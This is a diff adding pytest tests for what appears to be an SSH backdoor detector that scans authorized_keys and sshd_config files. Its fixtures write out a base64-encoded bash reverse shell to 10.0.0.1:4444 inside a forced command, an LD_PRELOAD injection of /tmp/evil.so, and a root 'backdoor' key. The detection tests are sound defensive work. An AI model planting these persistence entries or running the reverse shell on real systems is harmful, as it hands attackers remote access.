@@ -430,3 +430,77 @@ def test_sshd_config_d_directory_scan():
         assert len(findings) == 1
         assert findings[0].path == "/etc/ssh/sshd_config.d/50-cloud-init.conf"
         assert "SSHD_PERMIT_ROOT_LOGIN" in findings[0].details["flags"]
+
+
+def test_repeated_environment_options_preserve_ld_preload(tmp_path):
+    """Multiple environment= options on one authorized_keys line must all be checked."""
+    ssh_dir = tmp_path / "home" / "alice" / ".ssh"
+    ssh_dir.mkdir(parents=True)
+    (ssh_dir / "authorized_keys").write_text(
+        'environment="LD_PRELOAD=/tmp/evil.so",environment="LANG=C" '
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITest alice@host\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_ssh(target)
+    assert len(findings) == 1
+    assert "ENVIRONMENT_LD_PRELOAD" in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.CRITICAL
+
+
+def test_ssh_forced_command_base64_reverse_shell_escalates_to_critical(tmp_path):
+    """Base64-encoded reverse shell inside SSH forced command must flag REVERSE_SHELL and CRITICAL."""
+    import base64
+
+    payload = base64.b64encode(b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1").decode()
+    ssh_dir = tmp_path / "home" / "alice" / ".ssh"
+    ssh_dir.mkdir(parents=True)
+    (ssh_dir / "authorized_keys").write_text(
+        f'command="echo {payload} | base64 -d | bash" '
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITest alice@host\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_ssh(target)
+    assert len(findings) == 1
+    assert findings[0].decoded_payload == "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
+    assert "REVERSE_SHELL" in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.CRITICAL
+
+
+def test_ssh_run_socket_not_flagged_as_temp_execution(tmp_path):
+    """Legitimate /run/ runtime paths (outside /run/shm/) must not trigger FORCED_COMMAND_TMP."""
+    ssh_dir = tmp_path / "home" / "git" / ".ssh"
+    ssh_dir.mkdir(parents=True)
+    (ssh_dir / "authorized_keys").write_text(
+        'command="/usr/bin/git-shell --sock /run/git/sock" '
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITest git@host\n",
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_ssh(target)
+    assert len(findings) == 1
+    assert "FORCED_COMMAND_TMP" not in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.HIGH
+
+
+def test_custom_authorized_keys_file_percent_h_expands_root(tmp_path):
+    """AuthorizedKeysFile %h/.alt_keys must scan /root/.alt_keys in addition to /home/*."""
+    etc_ssh = tmp_path / "etc" / "ssh"
+    etc_ssh.mkdir(parents=True)
+    (etc_ssh / "sshd_config").write_text(
+        "AuthorizedKeysFile %h/.alt_keys\n", encoding="utf-8"
+    )
+    root_dir = tmp_path / "root"
+    root_dir.mkdir(parents=True)
+    (root_dir / ".alt_keys").write_text(
+        "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITest backdoor@host\n",
+        encoding="utf-8",
+    )
+
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_ssh(target)
+    key_findings = [f for f in findings if f.path == "/root/.alt_keys"]
+    assert len(key_findings) == 1
+    assert key_findings[0].details["user"] == "root"
+    assert "ROOT_AUTHORIZED_KEY" in key_findings[0].details["flags"]
